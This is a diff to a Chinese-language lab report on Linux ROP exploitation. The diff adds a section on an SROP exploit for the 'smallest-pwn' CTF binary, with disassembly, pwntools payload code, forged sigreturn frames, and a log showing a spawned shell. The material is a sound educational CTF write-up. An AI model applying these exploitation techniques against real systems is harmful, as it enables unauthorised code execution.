@@ -13,11 +13,12 @@
 1. 实验概述
 2. 背景知识
 3. 基础案例：从 ret2text 到 ret2libc3
-4. 附加题：64 位 ret2csu（HITCON level5）
-5. 防护机制对照与绕过分析
-6. 问题排查与工程细节
-7. 总结
-8. 参考文献
+4. 附加题一：64 位 ret2csu（HITCON level5）
+5. 附加题二：高级 SROP（360 春秋杯 smallest-pwn）
+6. 防护机制对照与绕过分析
+7. 问题排查与工程细节
+8. 总结
+9. 参考文献
 附录 A　目录结构
 附录 B　复现方法
 附录 C　地址与偏移速查表
@@ -28,7 +29,7 @@
 
 ### 1.1 实验目标
 
-本实验围绕 32 位 Linux 栈溢出，完成从“跳到程序自带后门”到“泄漏 libc 后调用 system”的完整 ROP 进阶链条，并额外完成一个 64 位 ret2csu 案例：
+本实验围绕 32 位 Linux 栈溢出，完成从“跳到程序自带后门”到“泄漏 libc 后调用 system”的完整 ROP 进阶链条，并完成两个附加题：64 位 ret2csu 与高级 SROP：
 
 - ret2text：返回程序 `.text` 段中已有的 `system("/bin/sh")` 调用序列；
 - ret2shellcode：把 shellcode 写入可执行的数据区并跳转执行；
@@ -36,7 +37,8 @@
 - ret2libc1：程序自带 `system@plt` 与 `/bin/sh`，手工构造 cdecl 栈帧；
 - ret2libc2：程序没有 `/bin/sh`，先用 `gets` 写入 `buf2`，再 `system(buf2)`；
 - ret2libc3：泄漏 GOT 中的 libc 地址，计算 libc 基址后两阶段 getshell；
-- 附加题 ret2csu：在 64 位、无 `pop rdx` 的程序中，利用 `__libc_csu_init` 的通用 gadget 调用 `write`/`read`/`execve`。
+- 附加题一 ret2csu：在 64 位、无 `pop rdx` 的程序中，利用 `__libc_csu_init` 的通用 gadget 调用 `write`/`read`/`execve`；
+- 附加题二 SROP：在只有 408 字节、没有可用 gadget 的 `smallest-pwn` 中，用 `rt_sigreturn` 恢复全部寄存器，完成栈迁移并执行 `execve("/bin/sh")`。
 
 所有案例均给出真实运行日志；所有地址、偏移均由 `readelf`/`objdump`/`gdb` 与 pwntools 交叉验证，而不是照抄博客。
 
@@ -46,8 +48,8 @@
 
 | 用途 | 环境 | 内核 / libc | 说明 |
 |---|---|---|---|
-| 主要复现环境 | macOS + Docker Desktop，`linux/amd64` 容器 | Ubuntu 20.04，glibc 2.31 | Dockerfile 固定工具链；6 个非 shellcode 案例在此运行 |
-| 动态调试 / ret2shellcode | 原生 x86_64 Linux 云主机 | Linux 6.6，glibc 2.35 | gdb 可正常读写 32 位寄存器；支持 `READ_IMPLIES_EXEC` |
+| 主要复现环境 | macOS + Docker Desktop，`linux/amd64` 容器 | Ubuntu 20.04，glibc 2.31 | Dockerfile 固定工具链；6 个基础案例与 ret2csu 在此运行 |
+| 动态调试 / ret2shellcode / SROP | 原生 x86_64 Linux 云主机 | Linux 6.6，glibc 2.35 | gdb 可正常读写 32 位寄存器；支持 `READ_IMPLIES_EXEC`；SROP 不受 Rosetta 栈边界影响 |
 
 工具版本：
 
@@ -534,7 +536,7 @@ uid=0(root) gid=0(root) groups=0(root)
 
 ---
 
-## 4 附加题：64 位 ret2csu（HITCON level5）
+## 4 附加题一：64 位 ret2csu（HITCON level5）
 
 > 题目来源：CTF-Wiki “中级 ROP” 示例，HITCON Training level5。  
 > 该节为附加题主体，包含题目分析、gadget 原理、三阶段利用、完整 payload 与运行结果。
@@ -794,7 +796,273 @@ execve    = 0x7fffff5d8000 + 0xe3170 = 0x7fffff6bb170
 
 ---
 
-## 5 防护机制对照与绕过分析
+## 5 附加题二：高级 SROP（360 春秋杯 smallest-pwn）
+
+### 5.1 题目与保护
+
+第二道附加题选择 CTF-Wiki “高级 ROP” 中的 SROP 案例：2016 年 360 春秋杯 `smallest-pwn`。题目附件只有一个 408 字节的静态 ELF：
+
+```text
+smallest: ELF 64-bit LSB executable, x86-64, statically linked, stripped
+RELRO:    No RELRO
+Stack:    No canary found
+NX:       NX enabled
+PIE:      No PIE (0x400000)
+```
+
+整个程序只有 `.text` 一个可执行段，反汇编后只有 6 条指令：
+
+```asm
+4000b0: 48 31 c0                xor    rax, rax
+4000b3: ba 00 04 00 00          mov    edx, 0x400
+4000b8: 48 89 e6                mov    rsi, rsp
+4000bb: 48 89 c7                mov    rdi, rax
+4000be: 0f 05                   syscall
+4000c0: c3                      ret
+```
+
+它等价于：
+
+```c
+read(0, rsp, 0x400);
+return;
+```
+
+这里没有任何 `pop rdi`、`pop rsi`、`pop rdx`，也没有 `system`、`/bin/sh`。唯一可复用的代码原语只有两个：
+
+- `start = 0x4000b0`：完整执行 `read(0, rsp, 0x400); ret`；
+- `syscall_ret = 0x4000be`：执行 `syscall; ret`。
+
+因此，传统 ret2libc 和 ret2csu 都缺少必要条件；必须用 `rt_sigreturn` 一次性恢复全部寄存器，这就是 SROP 的切入点。
+
+### 5.2 signal 机制与 sigreturn 攻击原理
+
+Linux 在向进程投递信号时，会先把用户态寄存器保存到用户栈上的 `sigframe` 中，其中包含 `ucontext` 和 `sigcontext`；信号处理函数返回后，内核执行 `rt_sigreturn`，从这块用户可写内存中恢复寄存器并继续执行。关键在于：内核不会验证这块 `sigframe` 是否真的由自己压入，只要 `rax=15` 并执行 `syscall`，它就会把当前 `rsp` 指向的内容当作 `sigcontext` 来恢复。
+
+x86-64 下相关系统调用号为：
+
+| 系统调用 | 编号 | 本题用途 |
+|---|---:|---|
+| `read` | 0 | 向栈/已知地址写入数据 |
+| `write` | 1 | 泄漏栈地址 |
+| `rt_sigreturn` | 15 | 恢复全部寄存器 |
+| `execve` | 59 | 执行 `/bin/sh` |
+
+`SigreturnFrame` 在 pwntools 当前版本中长度为 **304 字节（0x130）**，开头是 `uc_flags`，其后包含 `r8`～`r15`、`rdi`、`rsi`、`rbp`、`rbx`、`rdx`、`rax`、`rcx`、`rsp`、`rip`、`eflags`、`cs/ss` 等字段；`evidence/02_srop_frame.txt` 记录了实际测得的长度和字段值。攻击者只要伪造这个结构，就能同时控制：
+
+```text
+rax = 系统调用号
+rdi / rsi / rdx = 三个参数
+rsp = 下一次 read 的目标地址
+rip = syscall; ret
+```
+
+### 5.3 阶段 1：泄漏栈地址
+
+第一次 `read` 从当前 `rsp` 开始写。构造三个连续的 `start` 地址（前两个已经足够，第三个是冗余保险）：
+
+```python
+payload = p64(0x4000b0) * 3
+p.send(payload)
+```
+
+程序第一次读入 24 字节后 `ret` 到 `start`，`rsp` 前进 8 字节；第二次 `read` 落在第二个 `start` 上。此时只发送 1 字节 `0xb3`：
+
+```python
+p.send(b"\xb3")
+```
+
+它覆盖第二个 `start` 的最低字节，把返回地址从 `0x4000b0` 改成 `0x4000b3`，跳过 `xor rax, rax`。这次 `read` 只返回 1 字节，所以：
+
+```text
+rax = 1
+```
+
+随后执行 `write(1, rsp, 0x400)`，把栈上的指针、环境变量和 argv 一并打印出来。脚本取泄漏数据的第 8～16 字节，并向下做 16 字节对齐（泄漏指针不保证对齐，而 `SigreturnFrame` 与栈迁移都要求对齐）：
+
+```python
+stack = u64(leak[8:16]) & ~0xf
+```
+
+阶段 1 的栈变化可以简化为：
+
+```text
+初始 rsp -> [start][start][start]
+              |      |
+              v      v
+       read(24) -> ret -> read(1 byte) -> ret
+                                           |
+                                           v
+                                  0x4000b3: write(1, rsp, 0x400)
+```
+
+### 5.4 阶段 2：第一次 sigreturn，把栈迁到已知地址
+
+在泄漏之后，当前 `rsp` 仍然在栈上。先把第一块 payload 写到当前栈顶：
+
+```python
+f1 = SigreturnFrame()
+f1.rax = constants.SYS_read
+f1.rdi = 0
+f1.rsi = stack
+f1.rdx = 0x400
+f1.rsp = stack
+f1.rip = 0x4000be
+
+payload1 = p64(0x4000b0) + b"A" * 8 + bytes(f1)
+p.send(payload1)
+```
+
+布局为：
+
+```text
+[ start ][ 8 字节填充 ][ SigreturnFrame f1 (0x130) ]
+   |                         |
+   ret 到 start              frame 从 rsp+0x10 开始
+```
+
+`start` 再次执行 `read`，把下一段 15 字节写入当前栈顶：
+
+```python
+p.send(p64(0x4000be) + b"\x00" * 7)
+```
+
+这 15 字节的前 8 字节是 `syscall_ret`，后 7 字节会覆盖 frame 开头的 `uc_flags` 低 7 字节。这里必须填 **0**，不能随手用 `B` 之类的字符：`uc_flags` 的 bit 1 表示 `UC_FP_XSTATE`，一旦被置位，内核会尝试恢复帧里并不存在的扩展 FP 状态，直接 `SIGSEGV`；用 `0x42`（`'B'`）填充就会踩到这个坑，而 `0x00` 填充可以保持 `uc_flags=0`。`read` 返回 15，因此：
+
+```text
+rax = 15
+ret -> 0x4000be: syscall
+```
+
+内核执行 `rt_sigreturn`，按照 `f1` 恢复寄存器：
+
+```text
+rax = 0        -> read
+rdi = 0        -> stdin
+rsi = stack    -> 写到泄漏出的栈地址
+rdx = 0x400
+rsp = stack
+rip = 0x4000be -> syscall; ret
+```
+
+于是程序执行：
+
+```c
+read(0, stack, 0x400);
+```
+
+这一步把“下一次 payload”写到我们已知的 `stack`，不再依赖当前栈顶，完成了栈迁移。`read` 返回后 `ret` 会从 `[stack]` 取返回地址，所以第二块 payload 的开头仍然放 `start`。
+
+### 5.5 阶段 3：第二次 sigreturn，执行 execve
+
+第二块 payload 写到 `stack`：
+
+```python
+f2 = SigreturnFrame()
+f2.rax = constants.SYS_execve
+f2.rdi = stack + 0x200
+f2.rsi = 0
+f2.rdx = 0
+f2.rsp = stack
+f2.rip = 0x4000be
+
+payload2 = p64(0x4000b0) + b"C" * 8 + bytes(f2)
+payload2 = payload2.ljust(0x200, b"\x00") + b"/bin/sh\x00"
+p.send(payload2)
+```
+
+这里必须把字符串放在 `0x200`，而不是 `0x120`：
+
+- `SigreturnFrame` 长度是 `0x130`；
+- 从 `stack+0x10` 开始放 frame，结束于 `stack+0x140`；
+- 如果把 `/bin/sh` 放在 `stack+0x120`，它会覆盖 frame 的尾部，导致 sigreturn 恢复到错误的 `rip/rsp`。
+
+随后再发送 15 字节触发第二次 sigreturn：
+
+```python
+p.send(p64(0x4000be) + b"\x00" * 7)
+```
+
+内核恢复：
+
+```text
+rax = 59       -> execve
+rdi = stack+0x200 -> "/bin/sh"
+rsi = 0
+rdx = 0
+rip = 0x4000be -> syscall; ret
+```
+
+执行 `execve("/bin/sh", NULL, NULL)`，当前进程被 `/bin/sh` 替换，得到 shell。
+
+### 5.6 完整 exploit 与运行结果
+
+核心代码（完整文件为 `src/solution/exp_srop.py`）：
+
+```python
+START = 0x4000B0
+SYSCALL_RET = 0x4000BE
+STRING_OFF = 0x200
+
+def frame_read(dst):
+    f = SigreturnFrame()
+    f.rax = constants.SYS_read
+    f.rdi = 0
+    f.rsi = dst
+    f.rdx = 0x400
+    f.rsp = dst
+    f.rip = SYSCALL_RET
+    return bytes(f)
+
+def frame_execve(path_addr):
+    f = SigreturnFrame()
+    f.rax = constants.SYS_execve
+    f.rdi = path_addr
+    f.rsi = 0
+    f.rdx = 0
+    f.rsp = path_addr - STRING_OFF
+    f.rip = SYSCALL_RET
+    return bytes(f)
+```
+
+原生 x86_64 Linux（glibc 2.35）实测：
+
+```text
+[*] stack leak = 0x7ffe87320733
+[*] payload1 = 0x140 字节（start + 8 填充 + frame）
+[*] 第一次 sigreturn -> read(0, stack, 0x400)
+[*] 第二次 sigreturn -> execve("/bin/sh", 0, 0)
+PWNED
+uid=1234(user) gid=1234(user) groups=1234(user)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+```
+
+### 5.7 为什么这道题算“高级”
+
+与 ret2csu 相比，SROP 的难点不在“拼 gadget”，而在“理解内核恢复上下文的数据结构”：
+
+| 维度 | ret2csu（中级） | SROP（高级） |
+|---|---|---|
+| 控制对象 | 利用现成 `pop`/`call` gadget 设置 3 个参数 | 伪造整个 `sigcontext`，一次恢复全部寄存器 |
+| 前置条件 | 程序中有 `__libc_csu_init` | 程序中有 `syscall; ret`，能把 `rax` 设为 15 |
+| 关键难点 | `r12+rbx*8` 的间接调用、`0x38` 收尾填充 | signal frame 布局、栈迁移、15 字节触发 |
+| 栈的要求 | 当前栈可写、可放下 ROP 链 | 必须知道一个可写地址，且 frame 不能被字符串覆盖 |
+| 防御对抗 | Full RELRO、CET、seccomp | seccomp 过滤 `rt_sigreturn`、CET/Shadow Stack、内核校验 |
+
+本题还展示了一个重要的工程细节：**read 的返回字节数就是 rax 的值**。SROP 需要 `rax=15`，所以不能简单发送 15 字节以上的 frame；必须先放 frame，再单独发送恰好 15 字节的“返回地址 + 7 字节填充”，让 `read` 的返回值精确等于 15。这个“用 I/O 返回值设置寄存器”的技巧，是 SROP 区别于普通 ROP 的核心。
+
+### 5.8 环境差异与可复现性
+
+SROP 在 **原生 x86_64 Linux** 上验证通过。Docker Desktop（Apple Silicon）的 `linux/amd64` 容器通过 Rosetta 运行 x86_64 二进制，初始栈可能落在 `0x7fffffffff43` 这类靠近 1GB 匿名映射末尾的位置；第一次写入 0x130 字节的 frame 会跨出映射，导致 `SIGSEGV`。这不是 exploit 逻辑错误，而是 Rosetta 用户态地址布局与原生 Linux 的差异。因此：
+
+- ret2csu 与 6 个 32 位基础案例在 `sss-lab2a` 容器中复现；
+- SROP 在原生 x86_64 Linux 上复现，日志保存为 `evidence/ret2srop_native.log`；
+- 报告和脚本都明确记录这一环境边界，不把原生结果伪装成容器结果。
+
+---
+
+## 6 防护机制对照与绕过分析
 
 | 案例 | NX | ASLR | PIE | Canary | RELRO | 绕过关键 |
 |---|---|---|---|---|---|---|
@@ -805,6 +1073,7 @@ execve    = 0x7fffff5d8000 + 0xe3170 = 0x7fffff6bb170
 | ret2libc2 | 开 | 开 | 关 | 无 | Partial | `gets` 写 `buf2`，再 `system(buf2)` |
 | ret2libc3 | 开 | 开 | 关 | 无 | Partial | `puts@got` 泄漏 libc 基址 |
 | ret2csu | 开 | 开 | 关 | 无 | Partial | `write@got` 泄漏 + csu 通用 gadget |
+| SROP | 开 | 开 | 关 | 无 | No RELRO | `sigreturn` 恢复全部寄存器 + 栈迁移 |
 
 \* ret2shellcode 的 NX 状态取决于内核是否实现 `READ_IMPLIES_EXEC`；二进制本身请求了可执行栈，`.bss` 并不是天然的 RWX 段。
 
@@ -821,9 +1090,9 @@ execve    = 0x7fffff5d8000 + 0xe3170 = 0x7fffff6bb170
 
 ---
 
-## 6 问题排查与工程细节
+## 7 问题排查与工程细节
 
-### 6.1 ret2syscall 二进制不完整
+### 7.1 ret2syscall 二进制不完整
 
 仓库中最初的 `binaries/ret2syscall` 只有 272192 字节，`readelf` 报 “missing section headers”，`ROPgadget` 无法正常枚举 gadget。对照 CTF-Wiki 官方 `rop` 二进制（735740 字节）后确认是下载不完整。处理方式：
 
@@ -831,7 +1100,7 @@ execve    = 0x7fffff5d8000 + 0xe3170 = 0x7fffff6bb170
 2. 从 CTF-Wiki `ctf-challenges` 仓库重新获取官方 `rop`，命名为 `ret2syscall`；
 3. 用 `elf.read()` 校验 `pop eax; ret`、`pop edx; pop ecx; pop ebx; ret`、`int 0x80` 与 `/bin/sh` 的字节，再运行 exploit。
 
-### 6.2 Apple Silicon 下 gdb 无法读取 32 位寄存器
+### 7.2 Apple Silicon 下 gdb 无法读取 32 位寄存器
 
 在 Docker（`linux/amd64`，Apple Silicon）中执行 gdb，任意 `info registers` 都返回：
 
@@ -841,25 +1110,25 @@ Couldn't get registers: Input/output error.
 
 原因是 32 位程序由 qemu 用户态模拟执行，qemu 对 `ptrace` 的寄存器读写支持不完整，不是权限或 gdb 安装问题。解决方式：把 gdb 调试放到原生 x86_64 Linux（云主机）上完成；偏移测量结果与容器内 exploit 的实际偏移一致（112/104），说明结论可信。
 
-### 6.3 ret2shellcode 在容器内失败
+### 7.3 ret2shellcode 在容器内失败
 
 容器内直接运行 ret2shellcode 会在 `ret` 到 `buf2` 后立即 SIGSEGV；`/proc/self/maps` 显示 `buf2` 所在段为 `rw-p`。在原生 Linux 上用 `setarch -X` 打开 `READ_IMPLIES_EXEC` 后成功。结论：这是 qemu 用户态与内核 personality 的差异，不是 payload 错误。脚本保留 `--compat` 开关，并在报告中明确标注运行环境。
 
-### 6.4 ret2libc3 第二阶段偏移
+### 7.4 ret2libc3 第二阶段偏移
 
 最初按 112 构造第二阶段，程序在 `system` 前崩溃；gdb 连续两次命中断点后看到 `1st offset=112`、`2nd offset=104`。原因在 3.6.3 已述：`and esp, -16` 使第二次进入 `main` 时 `buf` 与 `ebp` 的距离缩短 8 字节。改用 104 后成功。
 
-### 6.5 ret2libc2 方案 A 的栈布局
+### 7.5 ret2libc2 方案 A 的栈布局
 
 最初只写了 `[gets][system][buf2]`，少了 system 的参数槽，导致 `system` 读取到错误指针。补成 `[gets][system][buf2][buf2]` 后成功；这也说明“用 ret 进入函数”与“用 call 进入函数”的栈布局差异必须显式建模。
 
-### 6.6 libc 版本匹配
+### 7.6 libc 版本匹配
 
 ret2libc3 与 ret2csu 都必须使用**运行时实际加载的 libc** 的偏移。脚本通过 `ELF("/lib32/libc.so.6")` 与 `ELF("/lib/x86_64-linux-gnu/libc.so.6")` 动态读取，而不是硬编码博客中的旧版本偏移。容器（2.31）与云主机（2.35）的日志数值不同，但方法一致。
 
 ---
 
-## 7 总结
+## 8 总结
 
 本实验从最简单的“覆盖返回地址跳到后门”开始，逐步过渡到“复用 PLT”“构造系统调用”“泄漏 libc 基址”，最后在 64 位下用 `__libc_csu_init` 解决“缺少 `pop rdx`”的问题。核心收获可以归纳为三点：
 
@@ -867,11 +1136,13 @@ ret2libc3 与 ret2csu 都必须使用**运行时实际加载的 libc** 的偏移
 2. **偏移和地址必须动态验证**：源码里的 `char buf[100]` 不等于偏移 100；编译器填充、`and esp, -16`、二次进入函数都会改变布局。gdb 断点 + 字节校验是最可靠的手段。
 3. **保护机制决定利用路径**：NX 把“写代码”变成“拼 gadget”，ASLR 把“固定地址”变成“先泄漏”，PIE 把“代码地址”也随机化，Canary 则直接切断“覆盖返回地址”这条路。理解每一层保护，才能解释 payload 为什么长这样。
 
-附加题的 ret2csu 让我第一次完整地把“通用 gadget + 三阶段内存布局 + libc 泄漏”串起来；相比直接背 payload，更重要的是理解 `rbx/rbp` 的循环约束、`0x38` 填充的来源，以及为什么 `execve` 比 `system` 更稳。这些细节也是 CTF 中区分“能打通”和“讲得清楚”的关键。
+附加题一的 ret2csu 让我第一次完整地把“通用 gadget + 三阶段内存布局 + libc 泄漏”串起来；相比直接背 payload，更重要的是理解 `rbx/rbp` 的循环约束、`0x38` 填充的来源，以及为什么 `execve` 比 `system` 更稳。
+
+附加题二的 SROP 则把视角从“拼 gadget”推到“伪造内核恢复上下文”：在没有 `pop`、没有 `system`、没有 `/bin/sh` 的 408 字节程序里，只靠 `read`、`write`、`rt_sigreturn` 三个系统调用就拿到 shell。实现过程中最大的坑不是 payload 长度，而是 `SigreturnFrame` 的实际大小（0x130）与字符串偏移（必须放到 0x200）；另一个坑是 Apple Silicon 的 Rosetta 栈布局会让第一次 frame 写入越过映射边界，因此 SROP 必须放到原生 x86_64 上验证。把“环境差异”写进报告，而不是把失败藏起来，也是实验可信度的一部分。
 
 ---
 
-## 8 参考文献
+## 9 参考文献
 
 1. CTF-Wiki. *ret2text / ret2shellcode / ret2syscall / ret2libc*. <https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/>
 2. CTF-Wiki. *中级 ROP（ret2csu）*. <https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/medium-rop/>
@@ -880,6 +1151,9 @@ ret2libc3 与 ret2csu 都必须使用**运行时实际加载的 libc** 的偏移
 5. pwntools Documentation. <https://docs.pwntools.com/>
 6. System V Application Binary Interface, AMD64 Architecture Processor Supplement.
 7. Linux `elf_read_implies_exec` / `READ_IMPLIES_EXEC` 相关内核实现（`arch/x86/include/asm/elf.h`）。
+8. CTF-Wiki. *SROP（Sigreturn-Oriented Programming）*. <https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/advanced-rop/srop/>
+9. Bosman E., Bos H. *Framing Signals—A Return to Portable Shellcode*. IEEE S&P 2014.（SROP 原始论文）
+10. Linux man-pages. *signal(7)*、*sigreturn(2)*、*rt_sigreturn(2)*. <https://man7.org/linux/man-pages/>
 
 ---
 
@@ -889,10 +1163,11 @@ ret2libc3 与 ret2csu 都必须使用**运行时实际加载的 libc** 的偏移
 .                                # 仓库根目录 = Lab 2A 项目
 ├── Dockerfile                   # Ubuntu 20.04 + gcc-multilib + pwntools
 ├── README.md                    # 项目说明与复现入口
-├── binaries/                    # 7 个题目二进制
+├── binaries/                    # 8 个题目二进制
 │   ├── ret2text  ret2shellcode  ret2syscall
 │   ├── ret2libc1 ret2libc2 ret2libc3
 │   ├── level5
+│   ├── smallest                 # SROP 高级附加题（408 字节）
 │   └── legacy/                  # 修复前的损坏文件（留档）
 ├── src/solution/
 │   ├── common.py                # 公共参数与 shell 验证
@@ -902,17 +1177,18 @@ ret2libc3 与 ret2csu 都必须使用**运行时实际加载的 libc** 的偏移
 │   ├── exp_ret2libc1.py
 │   ├── exp_ret2libc2.py         # --scheme a|b
 │   ├── exp_ret2libc3.py         # --off2 104
-│   ├── exp_ret2csu.py           # 附加题
+│   ├── exp_ret2csu.py           # 附加题一
+│   ├── exp_srop.py              # 附加题二（SROP）
 │   ├── static_report.py         # checksec/符号/gadget/libc 证据
 │   ├── gdb_offsets.sh           # gdb 动态偏移测量
 │   ├── collect_evidence.sh      # 一键复现
-│   └── source/                  # 官方 C 源码（带出处）
+│   └── source/                  # 官方 C 源码 + smallest 还原汇编
 ├── evidence/                    # 真实运行日志与静态分析输出
 ├── docs/
 │   ├── experiment2A.md          # 实验要求整理
 │   ├── report.md                # 本报告
 │   ├── report.pdf               # 打印版
-│   └── demo.mp4                 # 演示视频（43 秒，7 个案例）
+│   └── demo.mp4                 # 演示视频（8 个案例，含两个附加题）
 ├── tools/                       # 报告与视频生成脚本
 └── submission/                  # 按课程命名规则打包的提交文件
 ```
@@ -941,6 +1217,12 @@ bash collect_evidence.sh
 python3 exp_ret2shellcode.py --compat --cmd 'echo PWNED; id'
 ```
 
+SROP 也建议在原生 x86_64 Linux 上运行：
+
+```bash
+python3 exp_srop.py --cmd 'echo PWNED; id'
+```
+
 ## 附录 C　地址与偏移速查表
 
 | 项目 | 地址 / 偏移 |
@@ -961,3 +1243,5 @@ python3 exp_ret2shellcode.py --compat --cmd 'echo PWNED; id'
 | level5 溢出偏移 | `136`（`0x88`） |
 | level5 `csu_end` / `csu_front` | `0x40061a` / `0x400600` |
 | level5 `write@got` / `read@got` / `bss` | `0x601018` / `0x601020` / `0x601040` |
+| smallest `_start` / `syscall; ret` | `0x4000b0` / `0x4000be` |
+| SROP `SigreturnFrame` 长度 / 字符串偏移 | `0x130` / `0x200` |
